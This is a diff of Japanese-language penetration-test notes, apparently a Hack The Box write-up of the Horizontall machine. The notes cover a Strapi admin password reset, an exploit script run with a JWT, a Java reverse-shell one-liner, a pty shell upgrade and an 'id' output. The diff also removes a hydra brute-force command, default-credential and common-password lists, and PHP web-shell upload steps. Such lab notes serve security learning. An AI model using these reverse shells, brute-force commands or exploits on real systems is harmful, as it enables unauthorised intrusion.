@@ -180,9 +180,12 @@ by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
 John Doe というUsernameが記載されているが、SSHのアカウントかも？
 ![[assets/Pasted image 20220123102417.png]]
 
-wail, doe, johnという3人のアカウントがあるようだ。
+wail, doe, johnという3人がレビューを書いてるようだ。
 ![[Pasted image 20220123103404.png]]
 
+
+
+## Foothold
 
 ### 脆弱性を調べる
 
@@ -204,7 +207,6 @@ strapiのバージョンを確認すると、
 
 adminのパスワードをhoge123に変更してみるとうまくいった。
 無事にログインできた。
-
 
 ```text
 lqq(kali?kali)-[~/htb/horizontall]
@@ -252,54 +254,6 @@ $ python3 exploit.py -d api-prod.horizontall.htb -jwt eyJhbGciOiJIUzI1NiIsInR5cC
 
 
 
-
-
-
-
-### ブラウザにログインして、それっぽいID/PWで試し見る
-#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試す。
-
-```
-┌──(kali㉿kali)-[~/htb/markup]
-└─$ hydra -L ids.txt -P pass.txt 10.129.95.225 http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
-Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
-
-Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-11-22 09:05:29
-[DATA] max 16 tasks per 1 server, overall 16 tasks, 50 login tries (l:5/p:10), ~4 tries per task
-[DATA] attacking http-post-form://10.129.95.225:80/:username=^USER^&password=^PASS^:Wrong Credentials
-[80][http-post-form] host: 10.129.95.225   login: admin   password: password
-1 of 1 target successfully completed, 1 valid password found
-Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2021-11-22 09:05:35
-
-```
-
-```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
-```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
-
-### ソフトバージョンをもとに、github等で脆弱性まとめがないか
-
-### mfsconsole関連で攻撃方法がないか調べてみる。
-
-## Foothold
 ### Reverse shellを試してみる。
 ローカルマシン側で #netcat でリッスンさせる。
 ```text
@@ -316,23 +270,23 @@ String cmd="/bin/bash";
 Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
 ```
 
-
-### phpのリバースシェル
-#PHP の #Reverseshell は
-```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
-
-上記ファイルのIP/portを自身のIPと適当なポートにして
-アップロードする。
-
-Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる。
-```http://10.129.41.80/uploads/php-reverse-shell.php```
-
-### 使いやすいシェル
+### 使いやすいシェルにする
 
 ```
 python3 -c'import pty;pty.spawn("/bin/bash")'
 ```
+
+
+## サーバ内を探索
+
+```text
+strapi@horizontall:~/myapi$ id
+id
+uid=1001(strapi) gid=1001(strapi) groups=1001(strapi)
+```
+
+
+
 
 ## 管理者権限を取得
 
